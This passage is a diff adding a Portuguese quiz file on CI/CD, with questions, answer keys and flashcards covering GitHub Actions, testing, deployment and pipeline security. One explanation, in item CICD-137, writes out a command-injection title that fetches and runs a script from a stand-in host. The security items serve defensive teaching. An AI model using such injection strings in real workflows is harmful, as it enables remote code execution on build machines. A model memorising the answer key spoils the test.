@@ -1,0 +1,777 @@
+{
+  "title": "CI/CD",
+  "questions": [
+    {
+      "id": "cicd-m1-q01",
+      "code": "CICD-101",
+      "category": "Conceitual",
+      "concept": "Integração contínua",
+      "interleaving": false,
+      "question": "O que a **integração contínua** muda na rotina de um time?",
+      "options": [
+        "O trabalho é juntado em pedaços pequenos, todo dia.",
+        "O trabalho de todos é juntado no fim do projeto.",
+        "Cada pessoa testa sozinha só a parte que ela fez.",
+        "Cada mudança vai direto para o computador do cliente."
+      ],
+      "answerIndex": 0,
+      "explanation": "Antes, cada um fazia a sua parte e tudo se juntava no fim, com muitos erros de uma vez. Na integração contínua, cada pedaço pequeno entra logo, pelo menos uma vez por dia, e passa por testes automáticos.",
+      "week": 1
+    },
+    {
+      "id": "cicd-m1-q02",
+      "code": "CICD-102",
+      "category": "Aplicacao",
+      "concept": "Integração contínua",
+      "interleaving": false,
+      "question": "Três pessoas passam um mês em branches separadas e juntam tudo na sexta. O programa para. Por que é difícil achar a causa?",
+      "options": [
+        "O Git apagou uma parte dos arquivos.",
+        "Os testes do time só rodam às sextas.",
+        "Muita coisa mudou de uma vez só.",
+        "A branch principal ficou travada."
+      ],
+      "answerIndex": 2,
+      "explanation": "O defeito pode estar em qualquer mudança do mês, ou no encontro de duas delas. Quando se junta um pedaço por vez, o culpado quase sempre é o **último** pedaço.",
+      "week": 1
+    },
+    {
+      "id": "cicd-m1-q03",
+      "code": "CICD-103",
+      "type": "multi",
+      "category": "Conceitual",
+      "concept": "Workflow",
+      "interleaving": false,
+      "question": "Marque o que o arquivo de um workflow do GitHub Actions diz:",
+      "options": [
+        "O que faz ele começar",
+        "Quem pode ver o código",
+        "Qual e-mail recebe o aviso",
+        "Em que máquina o job roda"
+      ],
+      "answerIndices": [0, 3],
+      "explanation": "O `on` diz **quando** começar, como em um push. Cada job tem um `runs-on`, a **máquina**, e uma lista de passos. Quem vê o código e quem recebe e-mail são ajustes do GitHub, fora desse arquivo.",
+      "week": 1
+    },
+    {
+      "id": "cicd-m1-q04",
+      "code": "CICD-104",
+      "category": "Aplicacao",
+      "concept": "Workflow",
+      "interleaving": false,
+      "question": "O arquivo `loja.py` está no repositório, mas o passo falha: o Python não acha o arquivo. Por quê?",
+      "visual": {
+        "type": "code",
+        "title": ".github/workflows/ci.yml",
+        "code": "on: push\njobs:\n  testar:\n    runs-on: ubuntu-latest\n    steps:\n      - run: python3 loja.py"
+      },
+      "options": [
+        "O Ubuntu não vem com o Python instalado.",
+        "A máquina começa vazia, sem o seu código.",
+        "O nome do arquivo precisa vir com aspas.",
+        "O job precisa ter mais de um passo."
+      ],
+      "answerIndex": 1,
+      "explanation": "O workflow mora no repositório, mas roda em **outra máquina**, que começa sem os seus arquivos. Falta um passo antes: `uses: actions/checkout@v7`, que traz o código.",
+      "week": 1
+    },
+    {
+      "id": "cicd-m1-q05",
+      "code": "CICD-105",
+      "category": "Aplicacao",
+      "concept": "Workflow",
+      "interleaving": false,
+      "question": "Um job tem quatro passos: baixar o código, instalar, testar e empacotar. O teste falha. O que acontece?",
+      "options": [
+        "O passo de empacotar roda, e o job só avisa.",
+        "Os quatro passos rodam de novo, do começo.",
+        "O GitHub desfaz o commit com o defeito.",
+        "O passo de empacotar não roda, e o job falha."
+      ],
+      "answerIndex": 3,
+      "explanation": "Os passos rodam em ordem, e um que falha derruba o job. O commit continua no repositório, com um X vermelho ao lado. Quem conserta é você, com outro commit.",
+      "week": 1
+    },
+    {
+      "id": "cicd-m1-q06",
+      "code": "CICD-106",
+      "type": "assertion_reason",
+      "keepOptionOrder": true,
+      "category": "Conceitual",
+      "concept": "Integração contínua",
+      "interleaving": false,
+      "question": "Avalie as duas asserções e a relação entre elas:",
+      "assertions": {
+        "first": "Um certo verde ao lado do commit garante que o programa não tem defeitos.",
+        "second": "O workflow confere só o que alguém mandou conferir."
+      },
+      "options": [
+        "As asserções I e II são proposições verdadeiras, e a II é uma justificativa correta da I.",
+        "As asserções I e II são proposições verdadeiras, mas a II não é uma justificativa correta da I.",
+        "A asserção I é uma proposição verdadeira, e a II é uma proposição falsa.",
+        "A asserção I é uma proposição falsa, e a II é uma proposição verdadeira.",
+        "As asserções I e II são proposições falsas."
+      ],
+      "answerIndex": 3,
+      "explanation": "A I é falsa: o certo verde diz só que **os passos escritos** passaram. A II é verdadeira. Se ninguém escreveu um teste para o desconto, um desconto errado passa com o certo verde.",
+      "week": 1
+    },
+    {
+      "id": "cicd-m1-q07",
+      "code": "CICD-107",
+      "category": "Interleaving",
+      "concept": "Imagem vs Container",
+      "interleaving": true,
+      "question": "Um container apagado e criado de novo volta ao que está na imagem. Um job do GitHub Actions cria um arquivo e termina. Na próxima vez, o arquivo está lá?",
+      "options": [
+        "Sim: a máquina do GitHub guarda o disco.",
+        "Sim, mas só se a branch for a mesma.",
+        "Não: o job começa numa máquina nova.",
+        "Não, porque um job não cria arquivos."
+      ],
+      "answerIndex": 2,
+      "explanation": "É a mesma ideia: cada job ganha uma **máquina limpa**, que some no fim. O que precisa ficar tem de sair de lá: a imagem vai para um registro, e os arquivos, para um artefato.",
+      "week": 1
+    },
+    {
+      "id": "cicd-m1-q08",
+      "code": "CICD-108",
+      "category": "Interleaving",
+      "concept": "Processos",
+      "interleaving": true,
+      "question": "No Linux, todo comando termina com um código de saída. Como o GitHub Actions sabe que um passo com `run:` falhou?",
+      "options": [
+        "O código de saída não é zero.",
+        "O texto tem a palavra `error`.",
+        "O passo demora mais que os outros.",
+        "O comando não mostra nada na tela."
+      ],
+      "answerIndex": 0,
+      "explanation": "**Zero** quer dizer que deu certo, e outro número, que deu errado. Por isso um programa pode escrever \"erro\" na tela e o passo passar, se ele sair com zero. No terminal, `echo $?` mostra o código do último comando.",
+      "week": 1
+    },
+    {
+      "id": "cicd-m1-q09",
+      "code": "CICD-109",
+      "category": "Conceitual",
+      "concept": "Teste de unidade",
+      "interleaving": false,
+      "question": "Um teste tem três partes. Em que ordem elas vêm?",
+      "options": [
+        "executar → conferir → preparar",
+        "conferir → preparar → executar",
+        "preparar → executar → conferir",
+        "preparar → conferir → executar"
+      ],
+      "answerIndex": 2,
+      "explanation": "Primeiro você **prepara** os dados e o resultado esperado. Depois **executa** a função. Por fim, **confere** se os dois são iguais. Em inglês, essa ordem se chama *arrange, act, assert*.",
+      "week": 2
+    },
+    {
+      "id": "cicd-m1-q10",
+      "code": "CICD-110",
+      "category": "Aplicacao",
+      "concept": "Teste de unidade",
+      "interleaving": false,
+      "question": "O teste falhou assim. O que é o `220`?",
+      "visual": {
+        "type": "code",
+        "title": "Terminal",
+        "code": "    def test_desconto_comum():\n>       assert preco_final(200, 10) == 180\nE       assert 220.0 == 180\nE        +  where 220.0 = preco_final(200, 10)"
+      },
+      "options": [
+        "O preço que o teste enviou.",
+        "O valor que a função devolveu.",
+        "O valor que o teste esperava.",
+        "O número da linha com defeito."
+      ],
+      "answerIndex": 1,
+      "explanation": "O pytest troca cada parte pelo valor dela: `preco_final(200, 10)` virou `220`. O teste esperava `180`. A função **somou** o desconto, em vez de tirar.",
+      "week": 2
+    },
+    {
+      "id": "cicd-m1-q11",
+      "code": "CICD-111",
+      "category": "Aplicacao",
+      "concept": "Cobertura",
+      "interleaving": false,
+      "question": "O relatório diz 100% de cobertura, e mesmo assim um cliente acha um defeito. Como pode?",
+      "options": [
+        "As linhas rodaram, mas só com alguns valores.",
+        "A conta da cobertura inclui os comentários.",
+        "Os testes rodaram depois do programa pronto.",
+        "O pytest deixa de contar os testes repetidos."
+      ],
+      "answerIndex": 0,
+      "explanation": "A cobertura diz que linhas **foram executadas** nos testes. Ela não diz se o resultado foi conferido, nem se os valores difíceis foram usados. Pouca cobertura é mau sinal; muita não é garantia.",
+      "week": 2
+    },
+    {
+      "id": "cicd-m1-q12",
+      "code": "CICD-112",
+      "type": "multi",
+      "category": "Conceitual",
+      "concept": "Pirâmide de testes",
+      "interleaving": false,
+      "question": "Marque o que vale para o teste de **unidade**, comparado com o de ponta a ponta:",
+      "options": [
+        "Abre a página no navegador",
+        "Mostra melhor onde está o erro",
+        "Precisa do banco ligado",
+        "Roda em bem menos tempo"
+      ],
+      "answerIndices": [1, 3],
+      "explanation": "O teste de unidade olha uma função só: é **rápido** e aponta a causa. O de ponta a ponta usa o sistema inteiro, como uma pessoa faria. Ele pega erros que o outro não vê, mas é lento e caro de manter. Por isso há muitos do primeiro e poucos do segundo.",
+      "week": 2
+    },
+    {
+      "id": "cicd-m1-q13",
+      "code": "CICD-113",
+      "category": "Aplicacao",
+      "concept": "Teste de unidade",
+      "interleaving": false,
+      "question": "Uma função dá desconto só às segundas. O teste passa hoje, segunda, e falha amanhã. Qual o melhor conserto?",
+      "options": [
+        "Rodar o workflow somente às segundas-feiras.",
+        "Rodar o teste de novo, até ele passar.",
+        "Apagar o teste, que não é de confiança.",
+        "Fazer a função receber a data de fora."
+      ],
+      "answerIndex": 3,
+      "explanation": "A hora atual é um valor que o teste não controla. Se a data entra como **parâmetro**, o teste escolhe uma segunda e uma terça e confere as duas, em qualquer dia.",
+      "week": 2
+    },
+    {
+      "id": "cicd-m1-q14",
+      "code": "CICD-114",
+      "category": "Aplicacao",
+      "concept": "Pull request",
+      "interleaving": false,
+      "question": "O teste falhou no pull request, com um X vermelho. Mesmo assim, alguém juntou o código à `main`. O que faltava?",
+      "options": [
+        "Uma regra que exige o teste para juntar.",
+        "Um workflow que roda em todo commit.",
+        "Um segundo teste para a mesma função.",
+        "Um aviso por e-mail para o time inteiro."
+      ],
+      "answerIndex": 0,
+      "explanation": "Sozinho, o X é só um **aviso**. A proteção da branch faz dele uma **trava**: sem o teste verde, o botão de juntar não funciona.",
+      "week": 2
+    },
+    {
+      "id": "cicd-m1-q15",
+      "code": "CICD-115",
+      "category": "Interleaving",
+      "concept": "Prevencao de Erros",
+      "interleaving": true,
+      "question": "Em IHC, impedir o erro é melhor que mostrar uma boa mensagem depois dele. Que parte do CI segue essa ideia?",
+      "options": [
+        "O log, que mostra a linha em que o teste parou.",
+        "O e-mail, que avisa que o workflow falhou.",
+        "A regra, que não deixa juntar com teste vermelho.",
+        "O símbolo vermelho, que fica ao lado do commit."
+      ],
+      "answerIndex": 2,
+      "explanation": "O log, o e-mail e o símbolo **contam** que algo deu errado. A regra **impede** que o erro chegue à `main`. Os dois tipos são úteis, mas a trava vem primeiro.",
+      "week": 2
+    },
+    {
+      "id": "cicd-m1-q16",
+      "code": "CICD-116",
+      "category": "Interleaving",
+      "concept": "CrashLoopBackOff",
+      "interleaving": true,
+      "question": "No Kubernetes, um Pod fica em `CrashLoopBackOff`: o programa tem um erro de escrita e para ao ligar. Que passo do CI pegaria isso antes?",
+      "options": [
+        "Pedir mais memória para o Pod.",
+        "Ligar o programa antes de juntar.",
+        "Guardar o log do Pod que parou.",
+        "Trocar a sonda que vigia o Pod."
+      ],
+      "answerIndex": 1,
+      "explanation": "Um erro que aparece logo ao ligar é o mais fácil de pegar cedo: basta **ligar uma vez** no CI. As outras opções mexem no cluster, depois que o defeito já chegou lá.",
+      "week": 2
+    },
+    {
+      "id": "cicd-m1-q17",
+      "code": "CICD-117",
+      "category": "Aplicacao",
+      "concept": "Jobs em ordem",
+      "interleaving": false,
+      "question": "Os testes falharam, e a imagem foi enviada mesmo assim. O que falta neste arquivo?",
+      "visual": {
+        "type": "code",
+        "title": ".github/workflows/ci.yml",
+        "code": "jobs:\n  testes:\n    runs-on: ubuntu-latest\n    steps: ...\n  imagem:\n    runs-on: ubuntu-latest\n    steps: ..."
+      },
+      "options": [
+        "Pôr o job `testes` depois do outro.",
+        "Rodar os dois jobs na mesma máquina.",
+        "Usar o mesmo nome nos dois jobs.",
+        "Dizer que `imagem` precisa de `testes`."
+      ],
+      "answerIndex": 3,
+      "explanation": "Sem mais nada, os jobs começam **ao mesmo tempo**, e a ordem no arquivo não conta. Com `needs: testes`, o job `imagem` espera, e nem começa se os testes falharem.",
+      "week": 3
+    },
+    {
+      "id": "cicd-m1-q18",
+      "code": "CICD-118",
+      "category": "Conceitual",
+      "concept": "Registro de imagens",
+      "interleaving": false,
+      "question": "Um job constrói a imagem e a guarda num registro. Em que ordem ele trabalha?",
+      "options": [
+        "baixar o código → entrar no registro → construir → enviar",
+        "entrar no registro → enviar → baixar o código → construir",
+        "construir → baixar o código → enviar → entrar no registro",
+        "baixar o código → enviar → entrar no registro → construir"
+      ],
+      "answerIndex": 0,
+      "explanation": "Sem o **código**, não há `Dockerfile`. Sem **entrar** no registro, o envio é recusado. E só se envia o que já foi **construído**.",
+      "week": 3
+    },
+    {
+      "id": "cicd-m1-q19",
+      "code": "CICD-119",
+      "category": "Aplicacao",
+      "concept": "Tag da imagem",
+      "interleaving": false,
+      "question": "A loja está com um defeito, e você quer abrir exatamente o código que gerou aquela imagem. Que etiqueta ajuda?",
+      "options": [
+        "A palavra `latest`",
+        "O código do commit",
+        "O nome da branch",
+        "A data e a hora do envio"
+      ],
+      "answerIndex": 1,
+      "explanation": "Cada commit tem um código só dele. Com `loja:4f2a9c1`, você vai direto ao commit. A `latest` e a branch **andam**: amanhã apontam para outra imagem. A data obriga a procurar.",
+      "week": 3
+    },
+    {
+      "id": "cicd-m1-q20",
+      "code": "CICD-120",
+      "category": "Aplicacao",
+      "concept": "Registro de imagens",
+      "interleaving": false,
+      "question": "O workflow enviou a imagem para o `ghcr.io` pela primeira vez. Seu colega tenta baixar, sem entrar com conta, e não consegue. Por quê?",
+      "options": [
+        "Falta construir a imagem outra vez.",
+        "O GitHub guarda a imagem só por um dia.",
+        "A imagem nova começa como privada.",
+        "O colega usa outra versão do Docker."
+      ],
+      "answerIndex": 2,
+      "explanation": "No registro do GitHub, a imagem enviada começa **privada**. Se ela pode ser vista por todos, mude a visibilidade nas configurações do pacote. Se não pode, o colega precisa de acesso.",
+      "week": 3
+    },
+    {
+      "id": "cicd-m1-q21",
+      "code": "CICD-121",
+      "category": "Conceitual",
+      "concept": "Linter",
+      "interleaving": false,
+      "question": "O que o **Hadolint** faz num pipeline?",
+      "options": [
+        "Lê o `Dockerfile` e aponta más práticas.",
+        "Lê a imagem pronta e diminui o peso dela.",
+        "Liga o container e mede a memória.",
+        "Envia a imagem se ela estiver certa."
+      ],
+      "answerIndex": 0,
+      "explanation": "Ele é um **linter**: lê o texto e avisa, sem construir nada. Por ser rápido, vai no começo do pipeline. Ele reclama, por exemplo, de uma imagem base sem versão.",
+      "week": 3
+    },
+    {
+      "id": "cicd-m1-q22",
+      "code": "CICD-122",
+      "type": "assertion_reason",
+      "keepOptionOrder": true,
+      "category": "Conceitual",
+      "concept": "Uma imagem só",
+      "interleaving": false,
+      "question": "Avalie as duas asserções e a relação entre elas:",
+      "assertions": {
+        "first": "É melhor construir a imagem uma vez e levar a mesma do teste à produção.",
+        "second": "Uma imagem construída de novo pode sair diferente, mesmo com o mesmo código."
+      },
+      "options": [
+        "As asserções I e II são proposições verdadeiras, e a II é uma justificativa correta da I.",
+        "As asserções I e II são proposições verdadeiras, mas a II não é uma justificativa correta da I.",
+        "A asserção I é uma proposição verdadeira, e a II é uma proposição falsa.",
+        "A asserção I é uma proposição falsa, e a II é uma proposição verdadeira.",
+        "As asserções I e II são proposições falsas."
+      ],
+      "answerIndex": 0,
+      "explanation": "As duas são verdadeiras, e a II explica a I. Entre um build e outro, uma dependência pode ter mudado. Aí a produção receberia algo que **ninguém testou**. Com a mesma imagem, só a configuração muda.",
+      "week": 3
+    },
+    {
+      "id": "cicd-m1-q23",
+      "code": "CICD-123",
+      "category": "Interleaving",
+      "concept": "Cache de Build",
+      "interleaving": true,
+      "question": "No seu PC, refazer a imagem leva 5 segundos. No GitHub Actions, leva 2 minutos toda vez, com o mesmo `Dockerfile`. Por quê?",
+      "options": [
+        "O GitHub lê o `Dockerfile` de trás para a frente.",
+        "O registro recusa as camadas que já existem.",
+        "A máquina do job tem menos espaço no disco.",
+        "A máquina do job é nova e não tem o cache."
+      ],
+      "answerIndex": 3,
+      "explanation": "O cache das camadas fica na máquina que construiu. No Actions, ela é **outra a cada vez**. Dá para guardar o cache fora dela, no próprio GitHub ou no registro, e buscar no começo do job.",
+      "week": 3
+    },
+    {
+      "id": "cicd-m1-q24",
+      "code": "CICD-124",
+      "category": "Interleaving",
+      "concept": "ImagePullBackOff",
+      "interleaving": true,
+      "question": "O pipeline enviou a imagem `loja:4f2a9c`. No arquivo do Kubernetes está escrito `loja:4f2a9`. O que o Pod mostra?",
+      "options": [
+        "`CrashLoopBackOff`, porque o programa para logo.",
+        "`ImagePullBackOff`, porque esse nome não existe.",
+        "`Pending`, porque nenhum nó aceita esse nome.",
+        "`Running`, com a imagem de nome mais parecido."
+      ],
+      "answerIndex": 1,
+      "explanation": "Quem baixa a imagem pede um nome **exato**. Uma letra a menos e ela não é achada. Por isso é melhor o pipeline escrever a etiqueta no arquivo do que uma pessoa copiar.",
+      "week": 3
+    },
+    {
+      "id": "cicd-m1-q25",
+      "code": "CICD-125",
+      "category": "Conceitual",
+      "concept": "Entrega e implantação",
+      "interleaving": false,
+      "question": "O que separa a **implantação contínua** da entrega contínua?",
+      "options": [
+        "Na entrega contínua, ninguém precisa escrever testes.",
+        "Na entrega contínua, o código nunca chega à produção.",
+        "Na implantação contínua, vai ao ar sem ninguém aprovar.",
+        "Na implantação contínua, uma pessoa aprova cada envio."
+      ],
+      "answerIndex": 2,
+      "explanation": "Nas duas, cada mudança fica **pronta** para ir ao ar. Na entrega contínua, uma pessoa decide quando. Na implantação contínua, se tudo passou, vai sozinha. As duas têm a mesma sigla, CD.",
+      "week": 4
+    },
+    {
+      "id": "cicd-m1-q26",
+      "code": "CICD-126",
+      "category": "Aplicacao",
+      "concept": "Estratégias de publicação",
+      "interleaving": false,
+      "question": "A versão nova da loja não funciona junto com a antiga, e a loja não pode sair do ar. Há servidores sobrando. Que estratégia serve?",
+      "options": [
+        "Aos poucos: sai uma cópia antiga, entra uma nova.",
+        "Azul e verde: dois ambientes, e uma chave troca tudo.",
+        "Canário: a versão nova começa com poucos usuários.",
+        "Parar e trocar: sai tudo, e depois entra a nova."
+      ],
+      "answerIndex": 1,
+      "explanation": "No **azul e verde**, a versão nova liga num ambiente à parte, e todos passam de uma vez. O preço é ter o dobro de servidores por um tempo. Nas outras, ou as duas versões convivem, ou a loja para.",
+      "week": 4
+    },
+    {
+      "id": "cicd-m1-q27",
+      "code": "CICD-127",
+      "category": "Aplicacao",
+      "concept": "Estratégias de publicação",
+      "interleaving": false,
+      "question": "Um **canário** manda 10% dos usuários para a versão nova. Lá, 6% dos pedidos dão erro; na antiga, 0,2%. O que fazer?",
+      "options": [
+        "Voltar todos para a versão antiga.",
+        "Subir para 50% e olhar outra vez.",
+        "Passar todos e corrigir em seguida.",
+        "Esperar mais, sem mexer em nada."
+      ],
+      "answerIndex": 0,
+      "explanation": "O canário existe para isso: errar com **poucos** e desfazer logo. Subir o número só espalharia o erro. Repare que ele depende de medir: sem os números, ninguém saberia.",
+      "week": 4
+    },
+    {
+      "id": "cicd-m1-q28",
+      "code": "CICD-128",
+      "category": "Aplicacao",
+      "concept": "Aprovação",
+      "interleaving": false,
+      "question": "O pipeline testa, publica no ambiente de teste e só então pede a aprovação para a produção. Por que não pedir no começo?",
+      "options": [
+        "Porque o ambiente de teste não aceita aprovação.",
+        "Porque o GitHub só permite uma aprovação por dia.",
+        "Porque assim o pipeline inteiro termina antes.",
+        "Porque quem aprova já vê o que passou nos testes."
+      ],
+      "answerIndex": 3,
+      "explanation": "Aprovar antes é assinar sem ler. No fim, a pessoa tem o que olhar: os testes e a versão nova **funcionando** no ambiente de teste. E ela só é chamada se tudo antes passou.",
+      "week": 4
+    },
+    {
+      "id": "cicd-m1-q29",
+      "code": "CICD-129",
+      "type": "multi",
+      "category": "Conceitual",
+      "concept": "Voltar atrás",
+      "interleaving": false,
+      "question": "Marque o que ajuda a **voltar atrás** depressa:",
+      "options": [
+        "Juntar várias mudanças num envio só",
+        "Guardar a imagem da versão anterior",
+        "Publicar qualquer versão com um clique",
+        "Construir a versão antiga de novo"
+      ],
+      "answerIndices": [1, 2],
+      "explanation": "Voltar é **publicar de novo** a versão que funcionava. Se a imagem dela está guardada e o pipeline aceita qualquer versão, leva um minuto. Construir de novo demora e pode sair diferente.",
+      "week": 4
+    },
+    {
+      "id": "cicd-m1-q30",
+      "code": "CICD-130",
+      "category": "Aplicacao",
+      "concept": "Teste fumaça",
+      "interleaving": false,
+      "question": "Logo depois de publicar, o pipeline abre a página `/saude` da loja e para se ela não responder. Para que serve?",
+      "options": [
+        "Ver se o básico funciona no ar.",
+        "Ver se todas as telas abrem bem.",
+        "Medir quantos usuários cabem.",
+        "Trocar a versão sem parar a loja."
+      ],
+      "answerIndex": 0,
+      "explanation": "É um **teste fumaça**. Os testes de antes olharam o código; este olha o programa **no lugar dele**, com a rede e as senhas de verdade. Ele é curto, e não substitui os outros.",
+      "week": 4
+    },
+    {
+      "id": "cicd-m1-q31",
+      "code": "CICD-131",
+      "category": "Interleaving",
+      "concept": "Deployment",
+      "interleaving": true,
+      "question": "Você muda a imagem de um Deployment do Kubernetes e não escolhe mais nada. Que estratégia ele usa?",
+      "options": [
+        "Azul e verde, com dois ambientes iguais.",
+        "Canário, com poucos usuários na versão nova.",
+        "Aos poucos, com as duas versões no ar.",
+        "Parar e trocar, com um tempo fora do ar."
+      ],
+      "answerIndex": 2,
+      "explanation": "O padrão é trocar **aos poucos**: entra um Pod novo, sai um antigo. Por um tempo, as duas versões atendem. Parar e trocar também existe no Deployment, com o nome `Recreate`, mas é preciso pedir.",
+      "week": 4
+    },
+    {
+      "id": "cicd-m1-q32",
+      "code": "CICD-132",
+      "category": "Interleaving",
+      "concept": "Volume de Dados",
+      "interleaving": true,
+      "question": "A versão nova apagou uma coluna do banco, que fica num volume. Deu problema, e você voltou à imagem antiga. O que acontece?",
+      "options": [
+        "A coluna volta junto com a imagem antiga.",
+        "O volume é apagado e criado de novo.",
+        "O banco recusa ligar com a imagem antiga.",
+        "O programa volta, mas a coluna não volta."
+      ],
+      "answerIndex": 3,
+      "explanation": "A imagem traz o **programa**; os dados estão no volume, e ninguém os desfez. A versão antiga procura a coluna e falha. O cuidado comum: primeiro a versão que não usa a coluna, e só bem depois apagar.",
+      "week": 4
+    },
+    {
+      "id": "cicd-m1-q33",
+      "code": "CICD-133",
+      "category": "Aplicacao",
+      "concept": "Segredos",
+      "interleaving": false,
+      "question": "Você enviou uma senha no código, percebeu, apagou a linha e fez outro commit. Resolveu?",
+      "options": [
+        "Sim: o último commit vale por todos.",
+        "Não: ela continua no histórico do Git.",
+        "Sim, desde que o teste tenha passado.",
+        "Não, porque o Git recusa esse commit."
+      ],
+      "answerIndex": 1,
+      "explanation": "O commit antigo ainda está lá, e qualquer um que veja o repositório pode abri-lo. Conte a senha como vazada: **troque** por outra. A nova vai para os segredos do repositório, nunca para o código.",
+      "week": 5
+    },
+    {
+      "id": "cicd-m1-q34",
+      "code": "CICD-134",
+      "category": "Aplicacao",
+      "concept": "Segredos",
+      "interleaving": false,
+      "question": "O GitHub troca os segredos por `***` no log. Um invasor fez o job escrever o segredo em base64, e ele apareceu. Por que não foi escondido?",
+      "options": [
+        "Só o texto exato do segredo é escondido.",
+        "Só os segredos mais longos são escondidos.",
+        "Só os jobs que dão certo escondem segredos.",
+        "Só o dono do repositório vê os asteriscos."
+      ],
+      "answerIndex": 0,
+      "explanation": "Em base64, o texto é **outro**, e o GitHub não o reconhece. Foi o que aconteceu com quem usava a action `changed-files`, em março de 2025. Se o repositório é público, o log também é.",
+      "week": 5
+    },
+    {
+      "id": "cicd-m1-q35",
+      "code": "CICD-135",
+      "category": "Aplicacao",
+      "concept": "Segredos",
+      "interleaving": false,
+      "question": "Uma chave de verdade apareceu no log de um workflow. O que fazer **primeiro**?",
+      "options": [
+        "Apagar o log com a chave",
+        "Esconder o repositório",
+        "Rodar o workflow de novo",
+        "Trocar a chave por outra"
+      ],
+      "answerIndex": 3,
+      "explanation": "Alguém já pode ter copiado. Só a **troca** faz a chave antiga parar de valer. Depois, apague o log e descubra como ela foi parar lá.",
+      "week": 5
+    },
+    {
+      "id": "cicd-m1-q36",
+      "code": "CICD-136",
+      "category": "Conceitual",
+      "concept": "Cadeia de suprimentos",
+      "interleaving": false,
+      "question": "Seu workflow usa `alguem/ferramenta@v4`. Você não mexeu em nada, e amanhã ele roda um código diferente. Como pode?",
+      "options": [
+        "O GitHub troca a etiqueta sempre que sai uma versão nova.",
+        "A máquina baixa uma action parecida quando falta a certa.",
+        "O dono pode apontar a etiqueta `v4` para outro commit.",
+        "A etiqueta `v4` perde a validade depois de algum tempo."
+      ],
+      "answerIndex": 2,
+      "explanation": "A etiqueta é um nome que **pode mudar de lugar**. No ataque à `changed-files`, as etiquetas passaram a apontar para um código malicioso. Quem usava o código completo do commit ficou protegido.",
+      "week": 5
+    },
+    {
+      "id": "cicd-m1-q37",
+      "code": "CICD-137",
+      "category": "Aplicacao",
+      "concept": "Injeção de comando",
+      "interleaving": false,
+      "question": "Qualquer pessoa pode abrir um pull request neste repositório público. O que há de perigoso neste passo?",
+      "visual": {
+        "type": "code",
+        "title": ".github/workflows/ci.yml",
+        "code": "- name: Mostrar o título\n  run: |\n    echo \"${{ github.event.pull_request.title }}\""
+      },
+      "options": [
+        "O título pode não caber na tela do log.",
+        "O título pode trazer um comando junto.",
+        "O título pode mudar depois do envio.",
+        "O título pode ter letras com acento."
+      ],
+      "answerIndex": 1,
+      "explanation": "O GitHub cola o título **dentro do comando**, antes de rodar. Um título como `\"; curl site-ruim | sh; \"` vira comando. O conserto: pôr o título numa variável, em `env:`, e usar `\"$TITULO\"`.",
+      "week": 5
+    },
+    {
+      "id": "cicd-m1-q38",
+      "code": "CICD-138",
+      "type": "multi",
+      "category": "Conceitual",
+      "concept": "Menor privilégio",
+      "interleaving": false,
+      "question": "Um job só baixa o código e roda os testes. Marque o que faz sentido para ele:",
+      "options": [
+        "Permissão só de leitura do código",
+        "Permissão para enviar pacotes",
+        "A senha do servidor, por garantia",
+        "Nenhum segredo ao alcance dele"
+      ],
+      "answerIndices": [0, 3],
+      "explanation": "Se uma ferramenta do job for invadida, ela alcança **o que o job alcança**. Sem segredo e sem escrita, há pouco a roubar. É a ideia do menor privilégio: dar só o que a tarefa pede.",
+      "week": 5
+    },
+    {
+      "id": "cicd-m1-q39",
+      "code": "CICD-139",
+      "category": "Interleaving",
+      "concept": "Secret",
+      "interleaving": true,
+      "question": "No Kubernetes, um Secret aparece em base64. No ataque da semana, os segredos saíram em base64 no log. O que os dois casos mostram?",
+      "options": [
+        "Base64 protege, se a senha for bem longa.",
+        "Base64 só protege dentro de um cluster.",
+        "Base64 apaga a senha depois de usada.",
+        "Base64 muda a escrita, mas não protege."
+      ],
+      "answerIndex": 3,
+      "explanation": "Base64 é só **outro jeito de escrever**, e um comando desfaz. Por isso o Secret depende de quem pode ler no cluster, e o log do workflow precisa ser tratado como vazado.",
+      "week": 5
+    },
+    {
+      "id": "cicd-m1-q40",
+      "code": "CICD-140",
+      "category": "Interleaving",
+      "concept": "Permissões",
+      "interleaving": true,
+      "question": "No Linux, você evita usar o `root` para tudo. Qual é o cuidado parecido no pipeline?",
+      "options": [
+        "Dar ao `GITHUB_TOKEN` só a permissão que falta.",
+        "Rodar cada job num Ubuntu mais atualizado.",
+        "Guardar os logs por menos dias que o normal.",
+        "Pedir duas aprovações antes de cada commit."
+      ],
+      "answerIndex": 0,
+      "explanation": "O `root` pode tudo, e um erro com ele alcança tudo. Com o token do workflow é igual: `permissions: contents: read` no alto do arquivo, e mais acesso só no job que precisa.",
+      "week": 5
+    }
+  ],
+  "flashcards": [
+    { "id": "cicd-m1-fc01", "front": "O que é **integração contínua** (CI)?", "back": "Juntar mudanças pequenas ao código principal, pelo menos uma vez por dia, com testes automáticos a cada vez.", "tag": "Integração contínua", "week": 1 },
+    { "id": "cicd-m1-fc02", "front": "O que é um **pipeline**?", "back": "A sequência de etapas entre o seu commit e o programa no ar: construir, testar, publicar.", "tag": "Integração contínua", "week": 1 },
+    { "id": "cicd-m1-fc03", "front": "O que é **build**?", "back": "Transformar o código em algo pronto para rodar: compilar, juntar arquivos ou montar uma imagem.", "tag": "Integração contínua", "week": 1 },
+    { "id": "cicd-m1-fc04", "front": "O que é um **teste fumaça**?", "back": "Um teste curto, que vê se o básico funciona. O nome vem da eletrônica: ligou e saiu fumaça, nem continue.", "tag": "Integração contínua", "week": 1 },
+    { "id": "cicd-m1-fc05", "front": "Por que juntar mudanças **pequenas**?", "back": "Se algo quebra, a causa está no último pedaço. Não é preciso procurar no programa inteiro.", "tag": "Integração contínua", "week": 1 },
+    { "id": "cicd-m1-fc06", "front": "O que é um **workflow**?", "back": "Um arquivo no repositório que diz o que rodar sozinho, e quando. Fica em `.github/workflows/`.", "tag": "GitHub Actions", "week": 1 },
+    { "id": "cicd-m1-fc07", "front": "O que o `on:` define?", "back": "O **evento** que faz o workflow começar: um push, um pull request, um horário.", "tag": "GitHub Actions", "week": 1 },
+    { "id": "cicd-m1-fc08", "front": "Qual a diferença entre **job** e **step**?", "back": "- **Job**: um grupo de passos, com uma máquina só dele.\n- **Step**: um passo. Os passos rodam em ordem, um depois do outro.", "tag": "GitHub Actions", "week": 1 },
+    { "id": "cicd-m1-fc09", "front": "O que é um **runner**?", "back": "A máquina que roda o job. Você escolhe com `runs-on`, como `ubuntu-latest`.", "tag": "GitHub Actions", "week": 1 },
+    { "id": "cicd-m1-fc10", "front": "Qual a diferença entre `uses:` e `run:`?", "back": "- `uses:` chama uma **action** pronta.\n- `run:` roda um **comando** seu, como no terminal.", "tag": "GitHub Actions", "week": 1 },
